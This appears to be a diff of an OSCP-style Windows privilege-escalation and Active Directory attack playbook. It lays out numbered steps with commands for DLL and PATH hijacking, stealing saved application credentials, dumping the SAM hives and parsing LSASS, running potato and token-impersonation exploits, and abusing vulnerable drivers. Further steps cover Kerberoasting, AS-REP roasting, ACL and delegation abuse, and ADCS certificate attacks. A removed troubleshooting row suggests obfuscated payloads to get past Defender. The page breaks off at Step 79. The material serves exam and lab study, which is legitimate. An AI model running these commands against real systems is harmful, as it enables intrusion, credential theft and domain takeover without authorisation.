+$env:Path -split ';'
+```
+
+<b>Purpose:</b> find a PATH entry that a non-administrator can write and a privileged process searches.<br /><b>Prerequisites:</b> read access to the environment; write access for exploitation.<br /><b>Look for:</b> user-writable directories before the legitimate system directories.<br /><b>Decision:</b> a writable PATH directory is searched by a privileged service → plant a binary with the expected name. No privileged consumer → not a path.<br /><b>Next step:</b> 59<br /><b>Next:</b> inspect service DLLs for a more direct hijack.<br /><b>Common mistake:</b> planting a binary that the service calls with a full path. The PATH is irrelevant then.<br /><b>Evidence:</b> the PATH value, the directory ACL and the process that searches it.
+
+### Step 59 — Installed service DLLs
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+reg query HKLM\SYSTEM\CurrentControlSet\Services\<SERVICE_NAME>\Parameters /v ServiceDll
+icacls "C:\Path\To\Service.dll"
+```
+
+<b>Purpose:</b> identify a service DLL that is loaded by a privileged service and may be writable.<br /><b>Prerequisites:</b> the service name; read access to the registry and DLL.<br /><b>Look for:</b> a <code>ServiceDll</code> path in a writable directory, or a missing DLL the service will load.<br /><b>Decision:</b> writable DLL → back it up, replace it and restart the service. Writable directory but fixed DLL → check for a side-by-side or config hijack.<br /><b>Next step:</b> 60<br /><b>Next:</b> check installed applications for stored credentials.<br /><b>Common mistake:</b> replacing a DLL without matching the export table; the service will fail to load.<br /><b>Evidence:</b> the <code>ServiceDll</code> value and the ACL.
+
+### Step 60 — Extract credentials from installed applications
+
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+reg query HKCU\Software\SimonTatham\PuTTY\Sessions /s
+type %APPDATA%\WinSCP.ini
+type %APPDATA%\FileZilla\recentservers.xml
+```
+
+```powershell
+Get-ChildItem "$env:APPDATA" -Include *.ini, *.xml -Recurse -ErrorAction SilentlyContinue |
+  Select-String -Pattern "password|passwd|pwd|host"
+```
+
+<b>Purpose:</b> recover credentials stored by common administrative and file-transfer applications.<br /><b>Prerequisites:</b> the application must have been used by the current or a readable user profile.<br /><b>Look for:</b> saved session passwords, host names, user names and proxy credentials.<br /><b>Decision:</b> a credential is found → validate it. A host name reveals a new target → note it for lateral movement.<br /><b>Next step:</b> 61<br /><b>Next:</b> move to advanced local techniques if application data does not yield elevation.<br /><b>Common mistake:</b> assuming PuTTY stores plaintext passwords. Some versions store them encrypted or not at all; check the session entry.<br /><b>Evidence:</b> the application, profile path and recovered credential context.
+
+## Phase 9 — Advanced local techniques
+
+### Step 61 — SAM and SYSTEM (backup privilege)
 
 <b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
 
@@ -154,11 +785,9 @@ reg save HKLM\SAM C:\temp\sam.hive
 reg save HKLM\SYSTEM C:\temp\system.hive
 ```
 
-<b>Look for:</b> two hive files you can download (via SMB, <code>certutil</code>, or a base64 transfer).<br /><b>Decision:</b> files obtained → dump hashes offline with <code>impacket-secretsdump -sam sam.hive -system system.hive LOCAL</code>.<br /><b>Next:</b> pass-the-hash.<br /><b>Common mistake:</b> trying <code>reg save</code> without <code>SeBackupPrivilege</code> — it fails silently for a normal admin in some configurations.<br /><b>Evidence:</b> the hive files and the recovered hashes.
+<b>Purpose:</b> copy the local account hives for offline hash extraction.<br /><b>Prerequisites:</b> <code>SeBackupPrivilege</code> or an elevated token; a writable destination.<br /><b>Look for:</b> two hive files you can download via SMB, <code>certutil</code> or a base64 transfer.<br /><b>Decision:</b> files obtained → dump hashes offline with <code>impacket-secretsdump -sam sam.hive -system system.hive LOCAL</code>. Then try pass-the-hash or cracked passwords.<br /><b>Next step:</b> 62<br /><b>Next:</b> confirm which impersonation privilege you actually hold.<br /><b>Common mistake:</b> trying <code>reg save</code> without the privilege and assuming the hive is unreadable. Use <code>robocopy /b</code> with SeBackup.<br /><b>Evidence:</b> the hive files and the recovered hashes.
 
-## F. Token impersonation
-
-### Step 13 — Confirm the privilege
+### Step 62 — Confirm the privilege
 
 <b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
 
@@ -166,22 +795,21 @@ reg save HKLM\SYSTEM C:\temp\system.hive
 whoami /priv | findstr /i "Impersonate AssignPrimaryToken"
 ```
 
-<b>Look for:</b> <code>SeImpersonatePrivilege</code> <b>Enabled</b>.<br /><b>Decision:</b> enabled → Step 14. Present but disabled → try to enable it, or find a service that impersonates for you.<br /><b>Next:</b> Step 14.<br /><b>Common mistake:</b> confusing <code>Enabled</code> with <code>Disabled</code> in the output. The state column matters.<br /><b>Evidence:</b> the privilege line.
+<b>Purpose:</b> confirm the exact impersonation privilege and its state before running a potato exploit.<br /><b>Prerequisites:</b> any user shell.<br /><b>Look for:</b> <code>SeImpersonatePrivilege</code> <b>Enabled</b> or <code>SeAssignPrimaryTokenPrivilege</code> <b>Enabled</b>.<br /><b>Decision:</b> enabled → Step 63. Present but disabled → try to enable it, or find a service that impersonates for you. Absent → use another path.<br /><b>Next step:</b> 63<br /><b>Next:</b> choose a potato variant that matches the build.<br /><b>Common mistake:</b> confusing <code>Enabled</code> with <code>Disabled</code> in the output. The state column matters.<br /><b>Evidence:</b> the privilege line.
 
-### Step 14 — Potato-family exploit
+### Step 63 — Potato-family exploit
 
 <b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Documented
 
 ```shen
 PrintSpoofer.exe -i -c "cmd /c whoami"
 GodPotato.exe -cmd "cmd /c whoami"
+JuicyPotatoNG.exe -t * -p "C:\Windows\System32\cmd.exe" -a "/c whoami"
 ```
 
-<b>Look for:</b> <code>nt authority\system</code>.<br /><b>Decision:</b> the exploit fails → the OS build may have patched that specific technique (PrintSpoofer for older builds, GodPotato/RoguePotato for newer). Try the variant that matches the build.<br /><b>Next:</b> get a SYSTEM shell.<br /><b>Common mistake:</b> running a potato exploit on a build that patched it and concluding "SeImpersonate is useless". Try a different family member.<br /><b>Evidence:</b> <code>whoami</code> returning SYSTEM.
+<b>Purpose:</b> coerce a privileged token and impersonate it to obtain SYSTEM.<br /><b>Prerequisites:</b> an enabled impersonation privilege; a binary compatible with the target build.<br /><b>Look for:</b> <code>nt authority\system</code>.<br /><b>Decision:</b> the exploit works → stabilise the shell. It fails → the OS build may have patched that specific technique (PrintSpoofer for older builds, GodPotato/JuicyPotatoNG for newer). Try another variant.<br /><b>Next step:</b> 64<br /><b>Next:</b> check registry ACLs if impersonation is not available.<br /><b>Common mistake:</b> running a potato exploit on a build that patched it and concluding "SeImpersonate is useless". Try a different family member.<br /><b>Evidence:</b> <code>whoami</code> returning SYSTEM.
 
-## G. Registry and permissions
-
-### Step 15 — Registry key permissions
+### Step 64 — Registry key permissions
 
 <b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
 
@@ -190,11 +818,9 @@ Get-Acl HKLM:\SOFTWARE\<VENDOR> | Format-List
 Get-Acl HKLM:\SYSTEM\CurrentControlSet\Services\<SERVICE> | Format-List
 ```
 
-<b>Look for:</b> <code>FullControl</code> or <code>SetValue</code> granted to <code>Users</code>/<code>Authenticated Users</code> on a key that a privileged process reads.<br /><b>Decision:</b> writable key used by a service → change its <code>ImagePath</code> or configuration to point at your payload.<br /><b>Next:</b> restart the service.<br /><b>Common mistake:</b> picking a key nobody reads. Find the key that the vulnerable service actually consumes.<br /><b>Evidence:</b> the ACL and the value you changed.
+<b>Purpose:</b> find a registry key that a non-administrator can modify and a privileged process consumes.<br /><b>Prerequisites:</b> read access to the key; write access to change it.<br /><b>Look for:</b> <code>FullControl</code> or <code>SetValue</code> granted to <code>Users</code>/<code>Authenticated Users</code> on a key that a privileged process reads.<br /><b>Decision:</b> writable key used by a service → change its <code>ImagePath</code> or configuration to point at your payload. Then restart the service.<br /><b>Next step:</b> 65<br /><b>Next:</b> check local-only services for a network-facing path.<br /><b>Common mistake:</b> picking a key nobody reads. Find the key that the vulnerable service actually consumes.<br /><b>Evidence:</b> the ACL and the value you changed.
 
-## H. Network and listening services
-
-### Step 16 — Local-only services
+### Step 65 — Local-only services
 
 <b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
 
@@ -203,135 +829,331 @@ netstat -ano
 tasklist /svc
 ```
 
-<b>Look for:</b> listeners on <code>127.0.0.1</code> with a PID, especially on high ports.<br /><b>Decision:</b> an admin service bound to [localhost](http://localhost) → tunnel to it (portproxy or SSH) and attack it as root.<br /><b>Next:</b> pivot to the service.<br /><b>Common mistake:</b> ignoring [localhost](http://localhost) listeners because "there is nothing remote". They are often the intended privesc path.<br /><b>Evidence:</b> the <code>netstat</code> line with PID and the matching process.
+<b>Purpose:</b> find services bound to localhost that may run with higher privileges.<br /><b>Prerequisites:</b> any user shell.<br /><b>Look for:</b> listeners on <code>127.0.0.1</code> with a PID, especially on high ports.<br /><b>Decision:</b> an admin service bound to localhost → tunnel to it (portproxy or SSH) and attack it as root. No interesting listener → continue.<br /><b>Next step:</b> 66<br /><b>Next:</b> check token duplication and named pipes.<br /><b>Common mistake:</b> ignoring localhost listeners because "there is nothing remote". They are often the intended privilege-escalation path.<br /><b>Evidence:</b> the <code>netstat</code> line with PID and the matching process.
 
-## I. Automated enumeration
-
-### Step 17 — winPEAS
-
-<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
-
-```shen
-.\winPEASx64.exe
-```
-
-<b>Look for:</b> red "known vulnerability" blocks, service misconfigurations, credentials, AlwaysInstallElevated.<br /><b>Decision:</b> each red block still needs manual confirmation (Sections B-G).<br /><b>Next:</b> verify the top finding by hand.<br /><b>Common mistake:</b> pasting winPEAS output as a finding. The report needs the exploit you ran and its output.<br /><b>Evidence:</b> the scan output as an appendix.
-
-### Step 18 — PrivescCheck
-
-<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
-
-```powershell
-powershell -ep bypass -c ". .\PrivescCheck.ps1; Invoke-PrivescCheck -Extended"
-```
-
-<b>Look for:</b> a structured list of findings with severity, plus registry and policy checks winPEAS sometimes buries.<br /><b>Decision:</b> cross-reference with the manual pass; PrivescCheck is quieter and more readable in a report.<br /><b>Next:</b> exploit the confirmed finding.<br /><b>Common mistake:</b> running it without <code>-Extended</code> and missing policy checks.<br /><b>Evidence:</b> the exported report.
-
-## J. Kernel exploits
-
-### Step 19 — Match build to advisory
+### Step 66 — Token enumeration and duplication
 
 <b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
 
 ```shen
-systeminfo | findstr /B /C:"OS Name" /C:"OS Version" /C:"System Type"
+whoami /priv
+incognito.exe list_tokens -u
+incognito.exe execute -c "NT AUTHORITY\SYSTEM" cmd.exe
 ```
 
-<b>Look for:</b> a build number matching a local privilege-escalation CVE.<br /><b>Decision:</b> a match exists → read the exploit, confirm the architecture, and accept the crash risk. On the exam, prefer a configuration flaw.<br /><b>Next:</b> run only if a revert is acceptable.<br /><b>Common mistake:</b> running MS16-032/MS17-010-style exploits on a patched build and hanging the box.<br /><b>Evidence:</b> build number, exploit name, and the reason it applies.
+<b>Purpose:</b> enumerate available impersonation tokens and use one to run a command as another user.<br /><b>Prerequisites:</b> <code>SeImpersonatePrivilege</code>; <code>incognito.exe</code> on the target.<br /><b>Look for:</b> a <code>NT AUTHORITY\SYSTEM</code> or administrator token in the list.<br /><b>Decision:</b> a suitable token exists → execute a command in that context. No token → return to the potato or service paths.<br /><b>Next step:</b> 67<br /><b>Next:</b> enumerate named pipes for impersonation opportunities.<br /><b>Common mistake:</b> listing tokens but not checking the integrity level of the resulting process.<br /><b>Evidence:</b> the token list and the resulting <code>whoami</code>.
 
-## K. Decision tree: manual to automated
+### Step 67 — Named pipe enumeration
 
-| What you found | Do this | Do <b>not</b> |
-| --- | --- | --- |
-| <code>SeImpersonate</code> enabled | Potato family (Step 14) | Ignore it and run winPEAS |
-| Unquoted service path + writable dir | Plant binary, restart service (Step 05) | Overwrite the existing binary |
-| Service with weak config rights | <code>sc config</code> to your payload (Step 06) | Restart blindly without a backup |
-| Writable scheduled-task script | Replace payload (Step 08) | Wait a day for the trigger — run the task |
-| AlwaysInstallElevated = 1/1 | MSI payload (Step 10) | Assume one hive is enough |
-| Saved credentials in cmdkey | <code>runas /savecred</code> (Step 11) | Crack what is already usable |
-| SeBackupPrivilege | Dump SAM/SYSTEM (Step 12) | Try to read the hives directly |
-| Writable registry key | Repoint the service (Step 15) | Guess which key is used |
-| [Localhost](http://Localhost)-only service | Tunnel and attack it (Step 16) | Declare "no privesc" |
-| <b>Nothing after 20-30 min</b> | winPEAS (Step 17) | Repeat the same checks |
-| winPEAS noisy | PrivescCheck (Step 18) | Run kernel exploits blindly |
-| Build matches a CVE | Decide, then run (Step 19) | Crash the box on a hunch |
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
 
-<b>Hard rule:</b> if you are 45 minutes in with no vector, revert and re-read your own enumeration. A fresh pass beats a fourth scanner.
-
-## L. Troubleshooting
-
-| Symptom | Cause | Fix |
-| --- | --- | --- |
-| <code>accesschk</code> hangs | EULA prompt | Add <code>/accepteula</code> |
-| <code>sc</code> syntax error | Missing space after <code>=</code> | <code>binpath= "C:\path"</code> — the space is required |
-| Potato exploit returns nothing | Technique patched on this build | Try another family member or another path |
-| MSI installs but no callback | Architecture mismatch / listener | Rebuild for the target arch; check <code>LPORT</code> |
-| <code>reg save</code> access denied | No SeBackupPrivilege | Use another credential path |
-| Payload deleted by AV | Defender active | Try an obfuscated/encoded payload, or a different vector |
-| Shell dies instantly | Payload exits | Use a staged/looping payload; catch again |
-| RDP/PsExec fails but SMB works | Firewall on 3389/445 | Use WinRM (5985) or SMB-based exec |
-
-<b>Pivoting variant.</b> If the Windows host can only reach an internal pivot, a reverse shell to Kali will not connect. Forward a port from the pivot (<code>ssh -L</code>) and catch the shell there, or use a bind shell reached through <code>proxychains4</code>. Impacket through a pivot: <code>proxychains4 impacket-wmiexec <DOMAIN>/<USERNAME>:<PASSWORD>@<TARGET_IP></code>.
-
-## M. Quick workflow
-
-1. <code>whoami /priv</code> + <code>whoami /groups</code>.
-2. <code>systeminfo</code> + <code>wmic qfe</code>.
-3. Services: unquoted paths, writable binaries, <code>accesschk</code>.
-4. Scheduled tasks and their scripts.
-5. <code>AlwaysInstallElevated</code> both hives.
-6. <code>cmdkey /list</code>, unattend/sysprep, registry passwords.
-7. <code>SeImpersonate</code> → potato.
-8. Registry ACLs, [localhost](http://localhost) services.
-9. winPEAS → PrivescCheck.
-10. Kernel exploit last.
-
-## N. Evidence to preserve
-
-- <code>whoami /priv</code> (the privilege that justified the path).
-- <code>sc qc</code> output or the ACL that showed the misconfiguration.
-- The exact command that produced SYSTEM, and <code>whoami</code> afterwards.
-- <code>type C:\Users\Administrator\Desktop\proof.txt</code> plus <code>ipconfig</code> in one screenshot.
-- Any service you modified — note whether you restored it.
-
-## Defender and AppLocker posture
-
-### Step 20 — Check Windows Defender status
-
-<b>Priority:</b> Core · <b>Run on:</b> Windows · <b>Status:</b> Documented
+```shen
+pipelist.exe
+accesschk.exe /accepteula -w \\.\pipe\*
+```
 
 ```powershell
-Get-MpComputerStatus | Select-Object AntivirusEnabled, RealTimeProtectionEnabled, AntispywareEnabled, IsTamperProtected
+Get-ChildItem \\.\pipe\
 ```
 
-<b>Look for:</b> <code>True</code>/<code>False</code> for each protection flag on the target host.<br /><b>Decision:</b> real-time protection enabled → expect payloads and tools to be blocked; plan around it or use an approved bypass. Disabled → fewer obstacles, but still log your actions.<br /><b>Next:</b> read the effective AppLocker policy (Step 21) before executing anything.<br /><b>Common mistake:</b> assuming the host matches your lab image — query the actual state before choosing a technique.<br /><b>Evidence:</b> the cmdlet output showing the protection flags.
+<b>Purpose:</b> discover named pipes that a privileged service exposes and may impersonate clients on.<br /><b>Prerequisites:</b> <code>pipelist.exe</code> or PowerShell; <code>accesschk</code> for permissions.<br /><b>Look for:</b> world-writable pipes, predictable pipe names and pipes owned by privileged services.<br /><b>Decision:</b> a writable pipe connected to a privileged service → research the service's impersonation behaviour. A predictable pipe → consider a pipe-squatting attack with a cleanup plan.<br /><b>Next step:</b> 68<br /><b>Next:</b> check NTFS permissions for a privileged file write.<br /><b>Common mistake:</b> assuming a writable pipe is immediately exploitable. The service must impersonate the client.<br /><b>Evidence:</b> the pipe name, owner and ACL.
 
-### Step 21 — Read the effective AppLocker policy
+### Step 68 — NTFS permissions and privileged file writes
 
-<b>Priority:</b> Core · <b>Run on:</b> Windows · <b>Status:</b> Documented
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Documented
 
-<b>Prerequisites:</b> the <code>AppLocker</code> PowerShell module and appropriate permissions are needed to read the effective policy; this cmdlet-only query was not run against a live host for this note.
+```shen
+icacls "C:\Program Files\<VENDOR>"
+accesschk.exe /accepteula -w "C:\Program Files"
+mklink /J C:\temp\link "C:\Windows\System32"
+```
+
+<b>Purpose:</b> find a directory where a privileged process writes, or create a junction to redirect that write.<br /><b>Prerequisites:</b> write access to a directory used by a privileged process; junction creation is available to standard users, symlinks usually are not.<br /><b>Look for:</b> a privileged process writing to a user-writable directory, or a writable directory that can be replaced with a junction.<br /><b>Decision:</b> a privileged write can be redirected → point it at a protected target with a backup plan. No write → move on.<br /><b>Next step:</b> 69<br /><b>Next:</b> parse an LSASS dump if you have debug privilege.<br /><b>Common mistake:</b> creating a junction over a directory that already contains files; the operation fails or destroys data.<br /><b>Evidence:</b> the ACL, the junction target and the privileged write.
+
+### Step 69 — Extract credentials from an LSASS dump
+
+<b>Priority:</b> Advanced · <b>Run on:</b> kali · <b>Status:</b> Documented
+
+```bash
+pypykatz lsa minidump lsass.dmp
+```
+
+```bash
+impacket-secretsdump -sam sam.hive -system system.hive -security security.hive LOCAL
+```
+
+<b>Purpose:</b> recover logon credentials and hashes from a memory dump or registry hives.<br /><b>Prerequisites:</b> the dump/hive files from Step 48 or Step 61; <code>pypykatz</code> or <code>impacket</code> on Kali.<br /><b>Look for:</b> NTLM hashes, plaintext passwords, Kerberos keys and cached domain credentials.<br /><b>Decision:</b> a hash or password is recovered → validate it with pass-the-hash or a logon. No usable material → return to configuration paths.<br /><b>Next step:</b> 70<br /><b>Next:</b> check driver-loading privileges if you have them.<br /><b>Common mistake:</b> parsing a dump from a protected process and expecting plaintext. Credential Guard changes what is recoverable.<br /><b>Evidence:</b> the dump source and the recovered accounts (redact secrets in the report).
+
+### Step 70 — Load a vulnerable driver
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Environment Dependent
+
+```shen
+whoami /priv | findstr /i SeLoadDriver
+EoPLoadDriver.exe System\CurrentControlSet\Services\<SERVICE_NAME> C:\temp\driver.sys
+```
+
+<b>Purpose:</b> use <code>SeLoadDriverPrivilege</code> to load a vulnerable signed driver and escalate through it.<br /><b>Prerequisites:</b> <code>SeLoadDriverPrivilege</code>; a compatible vulnerable driver and loader; a build where the driver is not blocked.<br /><b>Look for:</b> a successful driver load and a privileged primitive from the driver exploit.<br /><b>Decision:</b> the driver loads and the exploit works → obtain SYSTEM. It fails → the driver may be blocked by HVCI or the build; do not keep loading random drivers.<br /><b>Next step:</b> 71<br /><b>Next:</b> move to the Active Directory track if the host is domain-joined.<br /><b>Common mistake:</b> loading an unsigned or incompatible driver and crashing the host. Verify the signature and architecture first.<br /><b>Evidence:</b> the privilege line, driver path and result.
+
+## Phase 10 — Active Directory privilege escalation (separate track)
+
+> <b>Stop:</b> local Administrator on a workstation is not domain Administrator. Use this phase only after local escalation is exhausted or the host is domain-joined and the evidence points to AD. Record domain credentials separately from local ones.
+
+### Step 71 — Confirm domain membership and context
+
+<b>Priority:</b> Core · <b>Run on:</b> target · <b>Status:</b> Syntax Checked
+
+```shen
+whoami /fqdn
+systeminfo | findstr /i "Domain"
+net config workstation
+```
 
 ```powershell
-Get-AppLockerPolicy -Effective | Select-Object -ExpandProperty RuleCollections
+Get-ComputerInfo | Select-Object CsDomain, CsDomainRole
 ```
 
-<b>Look for:</b> the rule collections and their enforcement mode (<code>Enforce</code> vs <code>AuditOnly</code>).<br /><b>Decision:</b> enforced rules block unsigned binaries from user-writable paths → use a signed binary or an allowed location. Audit-only → execution is logged but not blocked.<br /><b>Next:</b> pick an execution path that fits the policy, then verify with <code>whoami</code>.<br /><b>Common mistake:</b> reading the local GPO instead of the effective policy — merged domain rules can differ.<br /><b>Evidence:</b> the <code>-Effective</code> output and the enforcement mode you relied on.
+<b>Purpose:</b> confirm whether the host is domain-joined and what domain context the current token has.<br /><b>Prerequisites:</b> any user shell.<br /><b>Look for:</b> a domain name, the workstation role, and the logon domain of the current user.<br /><b>Decision:</b> domain-joined → continue with BloodHound and domain enumeration. Workgroup only → local privilege escalation is the whole game.<br /><b>Next step:</b> 72<br /><b>Next:</b> collect BloodHound data from Linux or Windows.<br /><b>Common mistake:</b> assuming a local account is a domain account. Check <code>whoami /fqdn</code> and the logon domain.<br /><b>Evidence:</b> domain name, host role and current user context.
 
-## O. Related pages
+### Step 72 — Collect BloodHound data from Linux
 
-- [Linux Privilege Escalation — Complete Command Reference](https://app.notion.com/p/4011e51238b58177854fcfe83c31ef5d)
-- [Post-Exploitation & Lateral Movement — NetExec and Impacket](https://app.notion.com/p/4011e51238b58119b91aee453db12b4c)
-- <mention url="https://app.notion.com/p/4011e51238b581bbadcbe10d66d5ce31" /> — shares that leak credentials
-- OSCP Attack Workflow — Start Here
+<b>Priority:</b> Core · <b>Run on:</b> kali · <b>Status:</b> Documented
 
-## P. References
+```bash
+bloodhound-python -u <USER> -p <PASSWORD> -d <DOMAIN> -ns <DOMAIN_CONTROLLER_IP> -c All
+```
 
-- HackTricks Windows privilege escalation: [https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/](https://book.hacktricks.wiki/en/windows-hardening/windows-local-privilege-escalation/)
-- winPEAS: [https://github.com/peass-ng/PEASS-ng/tree/master/winPEAS](https://github.com/peass-ng/PEASS-ng/tree/master/winPEAS)
-- PrivescCheck: [https://github.com/itm4n/PrivescCheck](https://github.com/itm4n/PrivescCheck)
-- GTFOBins equivalent for Windows (LOLBAS): [https://lolbas-project.github.io/](https://lolbas-project.github.io/)
+<b>Purpose:</b> collect users, groups, computers, sessions, ACLs and trusts for graph analysis.<br /><b>Prerequisites:</b> valid domain credentials and DNS resolution to the domain controller.<br /><b>Look for:</b> a ZIP/JSON collection you can import into BloodHound.<br /><b>Decision:</b> collection succeeds → import it and run the shortest-path queries. Collection fails → check DNS, LDAP signing and the account's rights.<br /><b>Next step:</b> 73<br /><b>Next:</b> use the Windows collector if the Linux collector is blocked.<br /><b>Common mistake:</b> collecting without <code>-ns</code> and failing name resolution. Point it at the DC.<br /><b>Evidence:</b> the collection command and the imported files.
 
-## Q. Verification note
+### Step 73 — Collect BloodHound data from Windows
 
-Windows command syntax was checked against documented <code>cmd</code>, <code>sc</code>, <code>reg</code> and PowerShell usage; <code>winPEASx64.exe</code>, <code>PrivescCheck.ps1</code>, <code>PrintSpoofer</code> and <code>GodPotato</code> are not installed on this Kali host, so those steps are <b>Documented</b>. Nothing was executed against a live Windows target, so no step is <b>Lab Tested</b>.
+<b>Priority:</b> Conditional · <b>Run on:</b> target · <b>Status:</b> Documented
+
+```shen
+SharpHound.exe -c All --zipfilename loot.zip
+```
+
+<b>Purpose:</b> collect the same graph data from a domain-joined Windows host.<br /><b>Prerequisites:</b> a domain user token; <code>SharpHound.exe</code> on the target.<br /><b>Look for:</b> a ZIP file containing the JSON collection.<br /><b>Decision:</b> collection succeeds → exfiltrate and import. It is blocked → fall back to the Linux collector or targeted LDAP queries.<br /><b>Next step:</b> 74<br /><b>Next:</b> look for Kerberoastable service accounts.<br /><b>Common mistake:</b> running SharpHound from a non-domain context and collecting almost nothing.<br /><b>Evidence:</b> the collection command and the ZIP hash.
+
+### Step 74 — Kerberoast service accounts
+
+<b>Priority:</b> Core · <b>Run on:</b> either · <b>Status:</b> Documented
+
+```bash
+impacket-GetUserSPNs <DOMAIN>/<USER>:<PASSWORD> -dc-ip <DOMAIN_CONTROLLER_IP> -request
+```
+
+```shen
+Rubeus.exe kerberoast /outfile:hashes.txt
+```
+
+<b>Purpose:</b> request service tickets for accounts with SPNs and extract crackable material.<br /><b>Prerequisites:</b> a domain user; the target accounts must have an SPN and a crackable password.<br /><b>Look for:</b> <code>$krb5tgs$</code> hashes and service accounts with privileged group membership.<br /><b>Decision:</b> a hash is obtained → crack it offline and validate the account. The account is a service account with local admin → use it for lateral movement.<br /><b>Next step:</b> 75<br /><b>Next:</b> check accounts without Kerberos preauthentication.<br /><b>Common mistake:</b> roasting every SPN and locking out accounts. Use a targeted request and respect lockout policy.<br /><b>Evidence:</b> the hash file and the cracked credential context.
+
+### Step 75 — AS-REP roast accounts without preauthentication
+
+<b>Priority:</b> Core · <b>Run on:</b> either · <b>Status:</b> Documented
+
+```bash
+impacket-GetNPUsers <DOMAIN>/ -usersfile <USERLIST> -dc-ip <DOMAIN_CONTROLLER_IP> -format hashcat -outputfile <OUTPUT_FILE>
+```
+
+```shen
+Rubeus.exe asreproast /format:hashcat /outfile:asrep.txt
+```
+
+<b>Purpose:</b> obtain crackable AS-REP material from accounts that do not require Kerberos preauthentication.<br /><b>Prerequisites:</b> a user list and domain reachability; no credentials are required for the Linux variant.<br /><b>Look for:</b> <code>$krb5asrep$</code> hashes.<br /><b>Decision:</b> a hash is obtained → crack it and validate the account. No vulnerable accounts → continue with ACL and delegation analysis.<br /><b>Next step:</b> 76<br /><b>Next:</b> inspect ACLs for a direct path to a privileged account.<br /><b>Common mistake:</b> using a huge user list and generating noise. Start with users found in BloodHound or LDAP.<br /><b>Evidence:</b> the hash file and the account.
+
+### Step 76 — Abuse ACLs: GenericAll, WriteDACL and ForceChangePassword
+
+<b>Priority:</b> Advanced · <b>Run on:</b> kali · <b>Status:</b> Documented
+
+```bash
+impacket-dacledit -action write -rights FullControl -principal <USER> -target <TARGET_ACCOUNT> <DOMAIN>/<USER>:<PASSWORD> -dc-ip <DOMAIN_CONTROLLER_IP>
+bloodyAD --host <DOMAIN_CONTROLLER_IP> -d <DOMAIN> -u <USER> -p <PASSWORD> add genericAll '<TARGET_ACCOUNT>' '<USER>'
+net rpc password '<TARGET_ACCOUNT>' '<NEW_PASSWORD>' -U '<DOMAIN>/<USER>%<PASSWORD>' -S <DOMAIN_CONTROLLER_IP>
+```
+
+<b>Purpose:</b> turn a delegated ACE into control of a privileged account or group.<br /><b>Prerequisites:</b> an ACE such as <code>GenericAll</code>, <code>WriteDACL</code> or <code>ForceChangePassword</code>; the right tooling.<br /><b>Look for:</b> the ACE in BloodHound or <code>impacket-dacledit</code>, and a successful password or ACL change.<br /><b>Decision:</b> you can reset a privileged account's password → log in and prove it. You can write the DACL → grant yourself the right you need, then use it.<br /><b>Next step:</b> 77<br /><b>Next:</b> check delegation if ACLs do not yield a path.<br /><b>Common mistake:</b> changing a production account without recording the original state. Prefer a reversible change and document it.<br /><b>Evidence:</b> the ACE, the command and the resulting access.
+
+### Step 77 — Abuse delegation
+
+<b>Priority:</b> Advanced · <b>Run on:</b> kali · <b>Status:</b> Documented
+
+```bash
+impacket-findDelegation <DOMAIN>/<USER>:<PASSWORD> -dc-ip <DOMAIN_CONTROLLER_IP>
+impacket-getST -spn <SPN> -impersonate Administrator <DOMAIN>/<USER>:<PASSWORD> -dc-ip <DOMAIN_CONTROLLER_IP>
+```
+
+```bash
+export KRB5CCNAME=Administrator.ccache
+impacket-psexec -k -no-pass <DOMAIN>/Administrator@<TARGET_IP>
+```
+
+<b>Purpose:</b> exploit unconstrained, constrained or resource-based constrained delegation to impersonate a privileged user.<br /><b>Prerequisites:</b> a delegation relationship and the rights to request a service ticket for the target SPN.<br /><b>Look for:</b> accounts or computers with delegation flags and a controllable SPN.<br /><b>Decision:</b> a ticket is obtained → use it with the cache and access the target service. No delegation → continue with ADCS or GPO paths.<br /><b>Next step:</b> 78<br /><b>Next:</b> check ADCS for a certificate path.<br /><b>Common mistake:</b> requesting a ticket for an SPN the account is not allowed to delegate to. Read the delegation flags first.<br /><b>Evidence:</b> the delegation finding, ticket and resulting access.
+
+### Step 78 — ADCS ESC1 and ESC8
+
+<b>Priority:</b> Advanced · <b>Run on:</b> kali · <b>Status:</b> Environment Dependent
+
+```bash
+certipy find -u <USER>@<DOMAIN> -p <PASSWORD> -dc-ip <DOMAIN_CONTROLLER_IP> -vulnerable
+certipy req -u <USER>@<DOMAIN> -p <PASSWORD> -ca <CA_NAME> -template <TEMPLATE> -upn administrator@<DOMAIN> -dc-ip <DOMAIN_CONTROLLER_IP>
+certipy auth -pfx administrator.pfx -dc-ip <DOMAIN_CONTROLLER_IP>
+```
+
+```bash
+certipy relay -ca <CA_HOSTNAME> -template <TEMPLATE>
+```
+
+<b>Purpose:</b> exploit misconfigured certificate templates or an unauthenticated ADCS relay path.<br /><b>Prerequisites:</b> a vulnerable template (ESC1) or an HTTP enrollment endpoint vulnerable to relay (ESC8); Certipy version matching the target.<br /><b>Look for:</b> <code>ESC1</code>/<code>ESC8</code> findings, a usable template, and a certificate that authenticates as a privileged account.<br /><b>Decision:</b> a certificate is issued → authenticate and prove the account. The relay path fails → check channel binding, EPA and the CA configuration.<br /><b>Next step:</b> 79<br /><b>Next:</b> check GPO control if ADCS is not the path.<br /><b>Common mistake:</b> assuming every ESC finding is exploitable. Confirm the template's enrollment rights and the CA's patch level.<br /><b>Evidence:</b> the Certipy finding, the certificate and the authenticated identity.
+
+### Step 79 — GPO abuse
+
+<b>Priority:</b> Advanced · <b>Run on:</b> target · <b>Status:</b> Environment Dependent
+
+```shen
